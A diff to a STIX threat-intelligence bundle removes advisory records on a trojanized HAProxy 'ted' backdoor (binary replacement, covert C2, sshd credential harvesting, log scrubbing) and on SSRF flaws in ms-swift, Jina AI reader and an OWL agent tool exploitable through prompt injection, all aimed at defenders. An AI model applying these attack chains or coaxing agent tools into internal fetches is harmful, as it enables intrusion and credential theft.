-      "description": "## Overview\n\nA previously undocumented Linux toolkit, identified by researchers as 'ted', has been discovered compiled directly into trojanized HAProxy load balancer binaries. This threat involves the replacement of legitimate binaries (including HAProxy 2.8.12, agetty, atd, and polkitd) on compromised Linux servers in South Korea. The implant functions as a stealthy interceptor that monitors inbound web traffic for specific URL and referer patterns, serving altered pages to selected targets. \n\nWhen triggered, the ted implant decrements HAProxy connection counters to prevent C2 traffic from appearing in backend logs or load balancer statistics. C2 communication occurs over raw sockets using standard HTTP/1.0 200 OK headers, allowing the operator to beacon, manage files, and execute shell commands. The toolkit also includes a trojanized sshd for password harvesting and employs rigorous anti-forensic measures, including the scrubbing of bash history and tampering with system logs (auth.log and audit/audit.log). Because this is a binary-level compromise rather than a software vulnerability, upgrading the application does not remediate the threat.\n\n## Attack Chain\n\n1. Attacker gains initial code execution on a Linux host, likely through exploitation of a portal or service (e.g., groupware).\n2. Attacker verifies root privileges to facilitate the replacement of core system binaries.\n3. Attacker replaces legitimate system binaries (HAProxy, crond, sshd, agetty, atd, polkitd) with trojanized versions containing the ted toolkit.\n4. Attacker forces the timestamp of the new crond binary to match the existing /usr/bin/ssh file to evade basic integrity monitoring.\n5. The implant intercepts incoming web traffic, checking for specific User-Agent, URL, and Referer patterns before serving malicious content.\n6. The implant writes C2 command bodies to a named pipe under /tmp and erases the request channel, ensuring no evidence reaches application logs.\n7. Attacker executes further commands, beacons, or steals plaintext credentials via the trojanized sshd component.\n8. Anti-forensic routines strip keywords like 'tmp', 'wget', and 'cron' from bash history and system logs to hide operational activity.\n\n## Impact\n\nThis campaign targets organizations in South Korea's automotive and media sectors. Successful exploitation allows for the covert interception and modification of web traffic, remote command execution, and the harvesting of plaintext credentials. As of September 2026, the activity has been linked to North Korean state-sponsored clusters, with defenders noting that the custom nature of the binary replacement and anti-forensic measures makes detection highly challenging without advanced binary integrity or memory analysis.\n\n## Recommendation\n\nPrioritized actions for detection engineering:\n- Perform binary integrity checks on critical system binaries (/usr/sbin/haproxy, /usr/sbin/sshd, /usr/bin/agetty) and compare hashes against known-good vendor builds.\n- Implement memory behavioral analysis to detect the presence of injected code or anomalous socket manipulation that circumvents standard connection logging.\n- Audit system logs and bash history for missing time gaps or systematic deletion of keywords associated with the ted implant (e.g., 'tmp', 'wget', 'cron').\n- Monitor for the creation of anomalous named pipes in /tmp and suspicious files identified in the IOC section, such as /tmp/jasper-log.\n- Given that HAProxy 2.8.12 is explicitly targeted, audit all internet-facing load balancers for unauthorized binary modifications regardless of reported version strings.\n",
-      "published": "2026-09-04T15:44:32.000Z",
-      "labels": [
-        "backdoor",
-        "linux",
-        "malware",
-        "network-security"
-      ],
-      "object_refs": [
-        "attack-pattern--3fc83c04-d94a-5ca3-9a9d-a73dbc36e527",
-        "attack-pattern--8b785ea3-4710-52c5-9958-733ad0741ae2",
-        "attack-pattern--a03365ac-fb7d-5f47-ba26-05523ae6a75a",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "indicator--58f34e99-db91-5f58-90b2-4951df243df6",
-        "indicator--85a2b274-69ce-5743-8016-59fb0cea134d",
-        "indicator--927f6a7f-75ad-5509-9635-aa399d7f0e47",
-        "indicator--ada71166-7ef7-5d1d-bda1-2d9553186bd4",
-        "indicator--b6e65d50-e96e-5c19-8a7b-7deeb2c8196d",
-        "indicator--d4f24828-7adf-55fb-a26b-43ecc1a75f48",
-        "indicator--ddd2f9e8-aac8-539d-8457-2d3019295a1e",
-        "indicator--edb982c6-754e-52d4-9281-74adca5089e1",
-        "software--07f104a7-77f7-5145-ad0e-39e6a10a5f26"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-ted-backdoor",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-ted-backdoor/"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-ted-backdoor",
-      "x_craftedsignal_event_id": "brief-2026-09-ted-backdoor",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-ted-backdoor/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:44:32.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
       "id": "report--e4c8e565-9f11-5042-9d0d-c4fbe80408f8",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-07T15:33:09.000Z",
@@ -97563,50 +96673,6 @@
     {
       "type": "report",
       "spec_version": "2.1",
-      "id": "report--ee22b67f-e3ae-5e69-9927-2d8e5372c150",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:31.000Z",
-      "modified": "2026-09-04T15:31:31.000Z",
-      "name": "Server-Side Request Forgery in ms-swift",
-      "description": "## Overview\n\nThe ms-swift software, specifically version 4.5.2, contains a critical server-side request forgery (SSRF) vulnerability within its OpenAI-compatible deployment API. The flaw stems from the application's failure to validate or filter media URLs before fetching them from remote sources. Attackers can exploit this by supplying malicious inputs into the 'image_url', 'audio_url', or 'video_url' parameters. When the application processes these parameters, it makes an outbound request to the specified destination. Because these requests lack redirect filtering or destination validation, unauthenticated remote attackers can leverage the affected server to interact with internal resources, probe sensitive network services, or query cloud metadata services (such as the IMDS endpoint at 169.254.169.254) to exfiltrate credentials or configuration metadata. This vulnerability poses a significant risk to organizations running internal services in cloud-hosted environments.\n\n## Impact\n\nSuccessful exploitation allows unauthenticated attackers to perform unauthorized requests on behalf of the vulnerable server, potentially leading to the discovery of internal infrastructure, unauthorized access to internal services, or the exfiltration of sensitive cloud instance identity and configuration data.\n\n## Recommendation\n\nPrioritized actions for security and infrastructure teams:\n- Identify all instances of ms-swift 4.5.2 within the environment and restrict their access to internal network resources and cloud metadata endpoints until a patch is applied.\n- Review web server access logs for requests containing suspicious 'image_url', 'audio_url', or 'video_url' parameters that point to internal IP ranges (e.g., 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16) or local loopback addresses (127.0.0.1).\n- Block or monitor outbound traffic from ms-swift deployment servers to common cloud metadata endpoints (169.254.169.254) using firewall or Egress filtering.\n",
-      "published": "2026-09-04T15:31:31.000Z",
-      "labels": [
-        "ssrf",
-        "web-vulnerability"
-      ],
-      "object_refs": [
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--6745ba76-9ae3-5d19-b95f-52de4cd35b54",
-        "vulnerability--ff236c46-f26b-5271-a15f-e1b68eaf058c"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-ms-swift-ssrf",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-ms-swift-ssrf/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85686"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-ms-swift-ssrf",
-      "x_craftedsignal_event_id": "brief-2026-09-04-ms-swift-ssrf",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-ms-swift-ssrf/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:31:31.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 7.5,
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
       "id": "report--ee261285-a88f-5f97-a7c6-adacf73c5679",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-17T18:10:58.000Z",
@@ -98274,48 +97340,6 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 8.3,
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
-      "id": "report--ef90cea3-2538-579a-9885-68c16c656b1d",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:16.000Z",
-      "modified": "2026-09-04T15:31:16.000Z",
-      "name": "SSRF Vulnerability in OWL DocumentProcessingToolkit",
-      "description": "## Overview\n\nThe OWL DocumentProcessingToolkit contains a critical server-side request forgery (SSRF) vulnerability within its extract_document_content tool. This flaw originates from a failure to perform adequate validation on caller-supplied URLs, specifically lacking necessary filtering for schemes, hosts, or IP addresses. Attackers can leverage prompt injection techniques to manipulate the input provided to the tool, compelling the server to perform requests against arbitrary internal network resources. Because the tool is designed to return the results of these fetches directly into the agent context, an attacker can effectively bridge the gap between public-facing inputs and protected internal network segments, potentially exfiltrating sensitive data that would otherwise be unreachable. This vulnerability poses a significant risk to any organization deploying the toolkit in an environment where the agent has access to internal endpoints.\n\n## Impact\n\nSuccessful exploitation of this vulnerability allows unauthorized access to internal resources by leveraging the server as a proxy. This can lead to the exfiltration of sensitive internal data, metadata, or configuration details, depending on the network services exposed internally. The impact is elevated by the automated nature of agent-based systems, which may grant the attacker seamless access to internal APIs or internal-only documentation services.\n\n## Recommendation\n\nPrioritize the immediate application of patches or vendor-provided updates for the DocumentProcessingToolkit as soon as they become available. Implement strict egress filtering on any server running the toolkit, restricting its ability to communicate with internal IP ranges or reserved network segments unless explicitly required for legitimate business processes. Ensure that any input provided to agentic tools is subjected to strict schema validation and allowlisting of URL schemes before being passed to the processing logic. Monitor webserver and application logs for unusual outbound request patterns originating from the DocumentProcessingToolkit process, specifically looking for requests directed at private network identifiers or internal hostnames.\n",
-      "published": "2026-09-04T15:31:16.000Z",
-      "object_refs": [
-        "attack-pattern--003dd11e-6b72-5943-8a73-a2bc6954b663",
-        "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--729e699a-29f5-5eaf-87d3-d84b4dce8304",
-        "vulnerability--59721a03-5463-520c-8f38-19a764d17f86"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-owl-document-processing-toolkit-ssrf",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-owl-document-processing-toolkit-ssrf/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85675"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-owl-document-processing-toolkit-ssrf",
-      "x_craftedsignal_event_id": "brief-2026-09-04-owl-document-processing-toolkit-ssrf",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-owl-document-processing-toolkit-ssrf/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:31:16.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 7.5,
       "x_craftedsignal_kev_status": "unknown"
     },
     {
@@ -99531,52 +98555,6 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 8.1,
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
-      "id": "report--f5e6cb96-d5ee-5525-ab59-33dc0739bad7",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:32:13.000Z",
-      "modified": "2026-09-04T15:32:13.000Z",
-      "name": "SSRF Vulnerability in Jina AI Reader via Incomplete Redirect Validation",
-      "description": "## Overview\n\nJina AI reader is susceptible to a Server-Side Request Forgery (SSRF) vulnerability identified as CVE-2026-85699. The flaw exists because the application performs URL validation exclusively on the initial request URL. If the initial URL returns an HTTP redirect, the application follows the subsequent location header without re-validating the final destination against the same security policies. This allows an attacker to supply a legitimate-looking URL that redirects to internal-only endpoints, such as local network services (e.g., localhost, 127.0.0.1) or cloud metadata service endpoints (e.g., 169.254.169.254). By chaining these redirects, an attacker can coerce the application into fetching sensitive internal content and returning the response data to the user, potentially leading to unauthorized data exposure or interaction with internal APIs.\n\n## Impact\n\nThe vulnerability allows an attacker to perform SSRF attacks, which can lead to the exfiltration of sensitive configuration data, cloud credentials from instance metadata services, or the reconnaissance of internal network infrastructure. Successful exploitation could compromise internal services that are not designed to be exposed to the internet.\n\n## Recommendation\n\n- Ensure that the Jina AI reader application is updated to the latest available version that patches the redirect validation logic for CVE-2026-85699.\n- Implement strict allowlists for destination URLs to ensure that the application only requests permitted domains.\n- Configure network-level egress filtering to prevent the application from making outbound requests to internal IP ranges (e.g., 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16) and link-local addresses (169.254.169.254) unless strictly necessary.\n",
-      "published": "2026-09-04T15:32:13.000Z",
-      "labels": [
-        "ssrf",
-        "web-vulnerability"
-      ],
-      "object_refs": [
-        "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d",
-        "attack-pattern--3866e24b-251c-5409-b390-26f7184d1897",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--935e7384-53c9-5377-b0b0-ec8f48492c00",
-        "vulnerability--894f3bf0-f58c-5619-a13a-b592b5822592"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-jina-ai-ssrf",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-jina-ai-ssrf/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85699"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-jina-ai-ssrf",
-      "x_craftedsignal_event_id": "brief-2026-09-04-jina-ai-ssrf",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-jina-ai-ssrf/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:32:13.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 7.5,
       "x_craftedsignal_kev_status": "unknown"
     },
     {
@@ -102398,13 +101376,6 @@
     {
       "type": "software",
       "spec_version": "2.1",
-      "id": "software--04b02ed6-204e-58eb-a7a9-05c6806df690",
-      "name": "surya (0.22.1)",
-      "vendor": "surya"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
       "id": "software--04c75bcb-578c-52b1-af90-b13cb0c13eb3",
       "name": "NBR200V2 (1.3.241127.071246)",
       "vendor": "Netcore"
@@ -102517,13 +101488,6 @@
       "id": "software--07e2fcc0-0c15-546d-9f64-8a89b8de6ab1",
       "name": "Cisco SD-WAN Cloud (\u003c 20.15.605)",
       "vendor": "Cisco"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
-      "id": "software--07f104a7-77f7-5145-ad0e-39e6a10a5f26",
-      "name": "HAProxy (2.8.12)",
-      "vendor": "HAProxy"
     },
     {
       "type": "software",
@@ -104367,13 +103331,6 @@
     {
       "type": "software",
       "spec_version": "2.1",
-      "id": "software--33e30197-ce5d-5daf-bd1e-8fad9a7b62a6",
-      "name": "LaVague (0.2.35)",
-      "vendor": "LaVague"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
       "id": "software--33f6eadb-311f-52df-bf98-4b665570804a",
       "name": "Appwrite (\u003c 2.0.0)",
       "vendor": "Appwrite"
@@ -105091,13 +104048,6 @@
       "id": "software--47292b94-f466-5b56-bded-4dc54075ad40",
       "name": "Aureus ERP (\u003c 1.5.0)",
       "vendor": "Aureus"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
-      "id": "software--47466d79-fae2-5885-93ba-e02e4e6b9295",
-      "name": "Plandex (2.2.1)",
-      "vendor": "Plandex"
     },
     {
       "type": "software",
@@ -106481,13 +105431,6 @@
     {
       "type": "software",
       "spec_version": "2.1",
-      "id": "software--6745ba76-9ae3-5d19-b95f-52de4cd35b54",
-      "name": "ms-swift (4.5.2)",
-      "vendor": "ms-swift"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
       "id": "software--67512582-62bb-5b57-a1fb-181991e2573c",
       "name": "Huly Platform (\u003c= 0.7.426)",
       "vendor": "Huly"
@@ -106917,13 +105860,6 @@
       "spec_version": "2.1",
       "id": "software--7276adcb-3254-5259-ad0e-ce7b376f7056",
       "name": "Mstore Api (\u003c= 4.20.0)"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
-      "id": "software--729e699a-29f5-5eaf-87d3-d84b4dce8304",
-      "name": "DocumentProcessingToolkit",
-      "vendor": "OWL"
     },
     {
       "type": "software",
@@ -108358,13 +107294,6 @@
     {
       "type": "software",
       "spec_version": "2.1",
-      "id": "software--935e7384-53c9-5377-b0b0-ec8f48492c00",
-      "name": "jina-ai reader",
-      "vendor": "Jina AI"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
       "id": "software--93992400-66b3-5133-a0f0-d30aa91b8f42",
       "name": "LERC (\u003c= 4.1.0)",
       "vendor": "Esri"
@@ -108913,13 +107842,6 @@
       "id": "software--a1d328e9-5e27-5094-8b65-062bf121a7a8",
       "name": "LaraDashboard (\u003e= 0.9.2, \u003c= 1.2.2)",
       "vendor": "LaraDashboard"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
-      "id": "software--a21f2152-d6d5-584f-8b5c-554b968f496b",
-      "name": "LLaMA-Factory (unspecified version)",
-      "vendor": "LLaMA-Factory"
     },
     {
       "type": "software",
@@ -111612,13 +110534,6 @@
     {
       "type": "software",
       "spec_version": "2.1",
-      "id": "software--e22125a3-1885-5738-a11a-47aeae5a6237",
-      "name": "QAnything (2.0.0)",
-      "vendor": "QAnything"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
       "id": "software--e225b126-d609-59f7-bd45-8dc0cd307c05",
       "name": "EMG8500 (\u003c 9.7.0.1)",
       "vendor": "Lantronix"
@@ -111880,13 +110795,6 @@
       "spec_version": "2.1",
       "id": "software--e84a1f4a-78a2-5a87-be12-79cb14f345c4",
       "name": "AWS Secrets Manager"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
-      "id": "software--e852b11e-71b9-587b-803e-567194a68258",
-      "name": "aider (\u003c= 0.86.3.dev)",
-      "vendor": "Aider"
     },
     {
       "type": "software",
@@ -112713,13 +111621,6 @@
       "id": "software--fc6fae1a-de1d-5b04-a843-352434772d84",
       "name": "@openclaw/whatsapp (\u003c 2026.8.1)",
       "vendor": "openclaw"
-    },
-    {
-      "type": "software",
-      "spec_version": "2.1",
-      "id": "software--fc83ce77-5a7a-546b-938a-2e0f93c8622f",
-      "name": "MegaParse (0.0.55)",
-      "vendor": "MegaParse"
     },
     {
       "type": "software",
@@ -114634,22 +113535,6 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
-      "id": "vulnerability--1542a8eb-6d43-56eb-91a6-15fd65dfda2e",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85674",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85674",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85674"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
       "id": "vulnerability--154e302c-bfba-5f90-9d41-5faa7d075e31",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -116266,22 +115151,6 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
-      "id": "vulnerability--2e8d7516-3be9-5f38-9595-d2a89e90e927",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85673",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85673",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85673"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
       "id": "vulnerability--2ec06a55-e2af-52d3-ab72-453403877b1f",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -117850,22 +116719,6 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
-      "id": "vulnerability--45c37940-dbe0-5939-acd5-18bf9820d5f6",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85690",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85690",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85690"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
       "id": "vulnerability--45c3fec5-25c7-5e49-b890-8854daac4609",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -119252,22 +118105,6 @@
           "source_name": "cve",
           "external_id": "CVE-2026-96876",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-96876"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
-      "id": "vulnerability--59721a03-5463-520c-8f38-19a764d17f86",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85675",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85675",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85675"
         }
       ]
     },
@@ -122586,22 +121423,6 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
-      "id": "vulnerability--894f3bf0-f58c-5619-a13a-b592b5822592",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85699",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85699",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85699"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
       "id": "vulnerability--89509eed-28e9-5d4d-882d-e5e2e41e0aeb",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -123284,22 +122105,6 @@
           "source_name": "cve",
           "external_id": "CVE-2023-41056",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2023-41056"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
-      "id": "vulnerability--960e0804-0f6d-557d-becd-00f6651e918d",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85671",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85671",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85671"
         }
       ]
     },
@@ -124746,22 +123551,6 @@
     {
       "type": "vulnerability",
       "spec_version": "2.1",
-      "id": "vulnerability--a8c53819-4663-528f-8e95-5d2462449a19",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85691",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85691",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85691"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
       "id": "vulnerability--a8c7e376-cb47-512f-9b06-0288acd30ff5",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -124916,22 +123705,6 @@
           "source_name": "cve",
           "external_id": "CVE-2026-91998",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-91998"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
-      "id": "vulnerability--ab4c702a-8150-58a5-a982-7a631e8e6939",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85687",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85687",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85687"
         }
       ]
     },
@@ -125716,22 +124489,6 @@
           "source_name": "cve",
           "external_id": "CVE-2026-97231",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-97231"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
-      "id": "vulnerability--b73ec216-abd1-5621-9de9-15f1ecfb88fa",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85694",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85694",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85694"
         }
       ]
     },
@@ -131204,22 +129961,6 @@
           "source_name": "cve",
           "external_id": "CVE-2026-15275",
           "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-15275"
-        }
-      ]
-    },
-    {
-      "type": "vulnerability",
-      "spec_version": "2.1",
-      "id": "vulnerability--ff236c46-f26b-5271-a15f-e1b68eaf058c",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "CVE-2026-85686",
-      "external_references": [
-        {
-          "source_name": "cve",
-          "external_id": "CVE-2026-85686",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85686"
         }
       ]
     },
